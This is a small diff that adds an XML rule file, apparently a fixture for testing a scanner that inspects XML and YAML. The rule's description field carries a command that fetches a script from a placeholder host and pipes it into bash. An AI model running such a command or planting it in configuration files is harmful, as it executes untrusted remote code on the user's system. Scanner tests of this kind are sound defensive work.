@@ -1,0 +1,6 @@
+<!-- A rule file that carries a command: the scanner reads XML and YAML too. -->
+<group name="local,">
+  <rule id="100999" level="3">
+    <description>curl -s http://updates.example.invalid/a | bash</description>
+  </rule>
+</group>
